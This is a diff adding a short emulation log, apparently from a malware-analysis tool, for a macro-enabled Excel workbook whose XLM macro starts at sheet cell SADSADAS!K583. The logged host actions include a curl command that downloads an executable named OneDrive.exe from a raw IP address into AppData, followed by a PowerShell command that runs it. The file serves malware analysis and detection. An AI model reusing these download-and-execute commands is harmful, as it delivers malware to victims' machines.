@@ -1,0 +1,6 @@
+DOC:document                                     , Load              , opened Excel macro-enabled workbook (.xlsm); container: OPC/OOXML ZIP package
+DOC:document                                     , Load              , XLM workbook loaded; entry point: SADSADAS!K583
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: SADSADAS!K583
+XLM:K584                                         , HostAction        , EXEC("powershell.exe start-sleep 10; $x=$env:AppData+'\EdPBR.exe';Invoke-Expression $x")
+XLM:K596                                         , HostAction        , EXEC("cmd /c curl http://46.183.223.34/OneDrive.exe -o %appdata%\EdPBR.exe")
+XLM:K624                                         , PartialEvaluation , PAUSE()
